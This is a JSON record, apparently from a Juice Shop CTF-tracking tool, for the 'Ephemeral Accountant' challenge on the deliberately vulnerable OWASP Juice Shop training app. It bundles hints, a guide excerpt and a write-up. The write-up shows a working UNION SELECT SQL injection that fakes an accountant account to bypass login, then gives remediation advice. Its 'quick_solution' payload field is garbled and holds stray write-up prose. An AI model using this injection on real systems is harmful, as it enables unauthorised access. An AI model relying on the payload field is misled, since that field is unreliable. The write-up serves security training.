@@ -1,0 +1,39 @@
+{
+  "ctfd_id": 25,
+  "name": "Ephemeral Accountant",
+  "value": 700,
+  "category": "Injection",
+  "description": "Log in with the (non-existing) accountant <i>acc0unt4nt@juice-sh.op</i> without ever registering that user. (Difficulty Level: 4)",
+  "solved_by_me": false,
+  "solves": 0,
+  "hints": {
+    "hint_1": {
+      "id": 25,
+      "cost": 0,
+      "content": "Try to create the needed user \"out of thin air\"."
+    },
+    "hint_2": {
+      "id": 10025,
+      "cost": 0,
+      "content": "https://pwning.owasp-juice.shop/companion-guide/latest/part2/injection.html#_log_in_with_the_non_existing_accountant_without_ever_registering_that_user"
+    }
+  },
+  "pwning_section": {
+    "url": "https://pwning.owasp-juice.shop/companion-guide/latest/part2/injection.html#_log_in_with_the_non_existing_accountant_without_ever_registering_that_user",
+    "section_id": "_log_in_with_the_non_existing_accountant_without_ever_registering_that_user",
+    "content": "Log in with the (non-existing) accountant without ever registering that user\n\nIn ths challenge you need to log in with a user that has\naccountant-level permissions, but does not really exist.\n\n\n\n\nTry to create the needed user \"out of thin air\".\n\n\nThe user literally needs to be ephemeral as in \"lasting for only a short time\".\n\n\nRegistering normally with the userâs email address will then obviously not solve this challenge. The Juice Shop will not even let you register as acc0unt4nt@juice-sh.op, as this would make the challenge unsolvable for you.\n\n\nGetting the user into the database some other way will also fail to solve this challenge. In case you somehow managed to do so, you need to restart the Juice Shop application in order to wipe the database and make the challenge solvable again.\n\n\nThe fact that this challenge is in the Injection category should already give away the intended approach."
+  },
+  "writeup": {
+    "file": "writeup/4-stars/ephemeral_accountant.md",
+    "content": "# Juice-Shop Write-up: Ephemeral Accountant\n\n## Challenge Overview\n\n**Title:** Ephemeral Accountant  \n**Category:** Injection  \n**Difficulty:** ⭐⭐⭐⭐ (4/6)\n\nThis challenge involves using SQL injection to simulate the login of a non-existent but temporarily created user \"acc0unt4nt@juice-sh.op\" without actually adding the account to the database permanently.\n\n## Tools Used\n\n- **Interception Proxy (e.g., Burp Suite):** To capture and modify the HTTP requests.\n\n## Methodology and Solution\n\n### Step 1: Analysis of Login Functionality\n\nInitially, I captured the typical HTTP POST request used for logging in which looks something like this:\n\n```http\nPOST /rest/user/login HTTP/1.1\nHost: 127.0.0.1:3000\nContent-Type: application/json\n\n{\n  \"email\": \"user@example.com\",\n  \"password\": \"password123\"\n}\n```\n\n### Step 2: Crafting the SQL Injection Payload\n\nGiven the constraints of the challenge (no actual account creation and no persistent modification of the database), I opted for an SQL injection using the `UNION SELECT` strategy to mimic the existence of an account temporarily during the query execution time.\n\n### Step 3: Injecting the Temporary User in the SQL Query\n\nI modified the login request payload to include the SQL injection. The key here was to construct a subquery within the UNION SELECT that mimics a legitimate user record:\n\n```http\nPOST /rest/user/login HTTP/1.1\nHost: 127.0.0.1:3000\nContent-Type: application/json\n\n{\n  \"email\": \"' UNION SELECT * FROM (SELECT 20 AS `id`, 'acc0unt4nt@juice-sh.op' AS `username`, 'acc0unt4nt@juice-sh.op' AS `email`, 'test1234' AS `password`, 'accounting' AS `role`, '123' AS `deluxeToken`, '1.2.3.4' AS `lastLoginIp`, '/assets/public/images/uploads/default.svg' AS `profileImage`, '' AS `totpSecret`, 1 AS `isActive`, 12983283 AS `createdAt`, 133424 AS `updatedAt`, NULL AS `deletedAt`) AS tmp WHERE '1'='1';--\",\n  \"password\": \"test1234\"\n}\n```\n\nWe observe that the server responsde with a JWT token, meaning that he accepted our connection :\n\n<img src=\"../assets/difficulty4/ephemeral_accountant_2.png\" alt=\"decrypting coupons\" width=\"500px\">\n\n### Solution Explanation\n\nThis SQL injection effectively creates a temporary row in the database for the duration of the query. The `UNION SELECT` clause constructs a complete user record, mirroring the structure expected by the application's login processing logic. By setting the `email` field in the injection to match the SQL query expected to retrieve a user, the application processes this \"ephemeral\" user as if it were legitimately present in the database.\n\nThe `WHERE '1'='1'` condition ensures that the injection always succeeds in matching the query context, bypassing the normal authentication process, and the comment `--` ensures any subsequent part of the real SQL query is ignored.\n\n### Remediation\n\n- **Use of Prepared Statements:** Always use parameterized queries or prepared statements to handle SQL queries. This approach ensures that the SQL execution engine treats the inputs as data rather than executable code.\n- **Use SQL Server-side verification:** Ensure that the account where user will log really exist in database by double checking it server-side.\n- **Input Validation:** Rigorous validation of all user inputs can reduce the risk of injection attacks. Inputs should be checked against expected patterns and sanitized.\n"
+  },
+  "quick_solution": {
+    "exploit_type": "sqli",
+    "payload": " strategy to mimic the existence of an account temporarily during the query execution time.\n\n### Step 3: Injecting the Temporary User in the SQL Query\n\nI modified the login request payload to include the SQL injection. The key here was to construct a subquery within the UNION SELECT that mimics a legitimate user record:\n\n",
+    "target_url": null,
+    "steps": []
+  },
+  "status": "pending",
+  "solved_at": null,
+  "flag": null
+}
